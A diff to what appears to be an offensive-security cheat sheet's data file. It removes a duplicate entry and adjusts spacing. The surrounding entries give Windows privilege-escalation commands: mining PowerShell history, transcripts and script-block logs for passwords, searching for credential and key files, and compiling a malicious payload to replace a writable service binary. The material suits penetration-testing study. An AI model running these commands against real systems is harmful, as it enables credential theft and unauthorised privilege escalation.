@@ -134,24 +134,6 @@ gci C:\\ -Recurse -File -Include *.kdbx,*.pcap,*.cap,*.bak,*.rdp,*.pfx,*.p12,*.k
                 code_language: powershell,
             },
             {
-                title: "Powershell history/ transcripts ",
-                description: "Retrieve sensitive information from Powershell history/ transcripts",
-                code: `# 1. get the command history
-Get-History
-
-# 2. retrieve the PSReadline history file and look for sensitive information
-(Get-PSReadlineOption).HistorySavePath
-type (Get-PSReadlineOption).HistorySavePath
-
-# 3. search for passwords in the event viewer (script-block)
-Get-WinEvent -FilterHashtable @{LogName='Microsoft-Windows-PowerShell/Operational'; Id=4104} |  Format-List TimeCreated, Id, Message | Out-File -FilePath ".\\PS_ScriptBlock_EventLog.txt"
-
-# 4. search for transcript files
-Get-ChildItem -Path C:\\ -Include *transcript* -File -Recurse -ErrorAction SilentlyContinue
-`,
-                code_language: powershell,
-            },
-            {
                 title: "Powershell history/ transcripts",
                 description: "Retrieve sensitive information from Powershell history/ transcripts",
                 code: `# 1. get the command history
@@ -228,7 +210,9 @@ Get-ModifiableServiceFile
 icacls.exe "C:\\Path\\to\\service.exe"
 
 # 3. create a malicious payload, e.g.:
+
 ### --- START PAYLOAD --- ###
+
 #include <stdlib.h>
 
 int main ()
@@ -242,6 +226,7 @@ int main ()
   return 0;
 }
 ### --- END PAYLOAD --- ###
+
 # COMPILE COMMAND:
 x86_64-w64-mingw32-gcc payload.c -o payload.exe
 
